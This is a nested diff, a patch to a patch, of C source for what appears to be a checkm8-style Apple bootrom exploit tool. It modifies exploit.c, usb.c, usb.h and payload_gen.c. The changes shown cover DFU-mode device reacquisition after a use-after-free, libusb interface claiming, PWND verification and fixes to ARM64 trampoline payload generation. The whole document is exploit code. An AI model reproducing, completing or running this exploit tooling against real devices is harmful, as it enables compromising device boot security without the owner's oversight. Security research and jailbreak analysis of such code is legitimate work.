@@ -1,5 +1,5 @@
 diff --git a/exploit.c b/exploit.c
-index bde417f..b269a55 100755
+index bde417f..d8f3855 100755
 --- a/exploit.c
 +++ b/exploit.c
 @@ -3,11 +3,17 @@
@@ -77,7 +77,7 @@ index bde417f..b269a55 100755
 +    char non_dfu_msg[200] = "";
 +    int rebind_done = 0;
 +    while(elapsed < timeout_sec) {
-+        usb_device_t d = usb_get_device_handle_ex(read_serial, 0);
++        usb_device_t d = usb_get_device_handle_ex(read_serial, 1);
 +        if(d) {
 +            if(usb_is_dfu(d)) return d;
 +            snprintf(non_dfu_msg, sizeof(non_dfu_msg), "FOUND Apple device but it is NOT in DFU mode (serial: %.80s) - put it in DFU mode!", d->serial);
@@ -126,7 +126,8 @@ index bde417f..b269a55 100755
 +        usb_log_ts(err);
 +        return sret;
 +    }
-+    // Match axi0mX ipwndfu: do NOT wait for URB completion; cancel immediately and do NOT run libusb_handle_events loop
++    // Match axi0mX ipwndfu: busy-wait briefly, cancel immediately, and do not
++    // run a general event loop that could complete unrelated transfers.
 +    struct timespec a, b;
 +    clock_gettime(CLOCK_MONOTONIC, &a);
 +    double ns = 0;
@@ -223,7 +224,6 @@ index bde417f..b269a55 100755
 +    reset_ret = usb_reset(device);
 +    if(reset_ret != 0 && reset_ret != LIBUSB_ERROR_NOT_FOUND) {
 +        usb_log_ts("ERROR: final reset failed; cannot verify PWND with an invalid handle.");
-+        free(payload);
 +        return NULL;
 +    }
 +    device = reacquire_dfu_clean_8947(device, 8.0, 1);
@@ -347,34 +347,8 @@ index bde417f..b269a55 100755
      if(argc >= 4 && !strcmp(argv[argc - 2], "--ecid")) {
          char *end = NULL;
          uint64_t ecid = strtoull(argv[argc - 1], &end, 0);
-diff --git a/include/usb.h b/include/usb.h
-index 6628aad..7421cb5 100755
---- a/include/usb.h
-+++ b/include/usb.h
-@@ -21,9 +21,13 @@
- typedef struct usb_device_t{
-     libusb_device_handle* handle;
-     int mode;
-+    int claimed_interface;
-     unsigned char serial[256];
- }* usb_device_t;
- 
-+void usb_log_ts(const char* msg);
-+void usb_hub_port_rebind_8947(usb_device_t device);
-+const char* usb_get_last_error();
- void usb_init();
- void usb_set_ecid(uint64_t ecid);
- void usb_exit();
-@@ -41,6 +45,7 @@ uint16_t usb_get_cpid(usb_device_t device);
- int usb_get_bdid(usb_device_t device);
- char* usb_get_identifier(usb_device_t device);
- usb_device_t usb_get_device_handle();
-+usb_device_t usb_get_device_handle_ex(int read_serial, int claim_interface);
- void usb_close(usb_device_t device);
- int usb_reset(usb_device_t device);
- int usb_ctrl_transfer(usb_device_t device, uint8_t bm_request_type, uint8_t b_request, uint16_t w_value, uint16_t w_index, unsigned char *data, uint16_t w_length, unsigned int timeout);
 diff --git a/usb.c b/usb.c
-index 491e1b3..57790fd 100755
+index 491e1b3..7d66f3f 100755
 --- a/usb.c
 +++ b/usb.c
 @@ -3,7 +3,11 @@
@@ -473,7 +447,7 @@ index 491e1b3..57790fd 100755
  void usb_init() {
      libusb_init(&usb_context);
  }
-@@ -100,93 +175,126 @@ int usb_is_dfu(usb_device_t device) {
+@@ -100,93 +175,138 @@ int usb_is_dfu(usb_device_t device) {
      return device->mode == DFU_MODE;
  }
  
@@ -549,10 +523,16 @@ index 491e1b3..57790fd 100755
 +            }
 +            int claimed = 0;
 +            int cret = -999;
-+            if(!claim_interface || device->mode == DFU_MODE) {
-+                // Open-only exploit reacquisition and reference DFU acquisition both avoid
-+                // configuration/claim operations on EP0.
++            if(!claim_interface) {
 +                claimed = 1;
++            } else if(device->mode == DFU_MODE) {
++                // PyUSB claims interface 0 for DFU class/interface requests (0x21/0xa1).
++                // Keep that ownership for every reacquisition, including post-UaF.
++                cret = libusb_claim_interface(device->handle, 0);
++                if(cret == 0) {
++                    claimed = 1;
++                    device->claimed_interface = 0;
++                }
 +            } else if(device->mode > RECOVERY_MODE_2) {
 +                cret = libusb_claim_interface(device->handle, 1);
 +                if(cret == 0) {
@@ -636,7 +616,13 @@ index 491e1b3..57790fd 100755
 -    else {
 -        libusb_release_interface(device->handle, 0);
 +    if(device->claimed_interface >= 0) {
-+        libusb_release_interface(device->handle, device->claimed_interface);
++        int rret = libusb_release_interface(device->handle, device->claimed_interface);
++        if(rret != 0 && rret != LIBUSB_ERROR_NO_DEVICE && rret != LIBUSB_ERROR_NOT_FOUND) {
++            char msg[180];
++            snprintf(msg, sizeof(msg), "USB interface %d release returned %d (%s).", device->claimed_interface, rret, libusb_error_name(rret));
++            usb_log_ts(msg);
++        }
++        device->claimed_interface = -1;
      }
      libusb_close(device->handle);
      free(device);
@@ -658,7 +644,7 @@ index 491e1b3..57790fd 100755
      return ret;
  }
  
-@@ -363,20 +471,25 @@ int usb_async_ctrl_transfer(usb_device_t device, uint8_t bm_request_type, uint8_
+@@ -363,20 +483,25 @@ int usb_async_ctrl_transfer(usb_device_t device, uint8_t bm_request_type, uint8_
  }
  
  usb_device_t usb_reconnect(usb_device_t device, float wait) {
@@ -693,3 +679,51 @@ index 491e1b3..57790fd 100755
  }
 -
 -
+diff --git a/include/usb.h b/include/usb.h
+index 6628aad..7421cb5 100755
+--- a/include/usb.h
++++ b/include/usb.h
+@@ -21,9 +21,13 @@
+ typedef struct usb_device_t{
+     libusb_device_handle* handle;
+     int mode;
++    int claimed_interface;
+     unsigned char serial[256];
+ }* usb_device_t;
+ 
++void usb_log_ts(const char* msg);
++void usb_hub_port_rebind_8947(usb_device_t device);
++const char* usb_get_last_error();
+ void usb_init();
+ void usb_set_ecid(uint64_t ecid);
+ void usb_exit();
+@@ -41,6 +45,7 @@ uint16_t usb_get_cpid(usb_device_t device);
+ int usb_get_bdid(usb_device_t device);
+ char* usb_get_identifier(usb_device_t device);
+ usb_device_t usb_get_device_handle();
++usb_device_t usb_get_device_handle_ex(int read_serial, int claim_interface);
+ void usb_close(usb_device_t device);
+ int usb_reset(usb_device_t device);
+ int usb_ctrl_transfer(usb_device_t device, uint8_t bm_request_type, uint8_t b_request, uint16_t w_value, uint16_t w_index, unsigned char *data, uint16_t w_length, unsigned int timeout);
+diff --git a/payload_gen.c b/payload_gen.c
+index 36261c9..e891a62 100755
+--- a/payload_gen.c
++++ b/payload_gen.c
+@@ -49,7 +49,7 @@ char* thumb_trampoline(uint32_t src, uint32_t dest) {
+ }
+ 
+ char* asm_arm64_x7_trampoline(uint64_t src) {
+-    char* trampoline = malloc(sizeof(16));
++    char* trampoline = malloc(16);
+     *(uint64_t*) trampoline = 0xd61f00e058000047;
+     *(uint64_t*) (trampoline + sizeof(uint64_t)) = src;
+     return trampoline;
+@@ -109,7 +109,7 @@ int add_trampoline64_asm_arm64_x7_trampoline(unsigned char* payload, size_t payl
+         val[i] = trampoline64[i];
+     }
+     
+-    char* ptr = memmem(payload, payload_len, &val, sizeof(16));
++    char* ptr = memmem(payload, payload_len, val, sizeof(val));
+     if(!ptr) {
+         return -1;
+     }
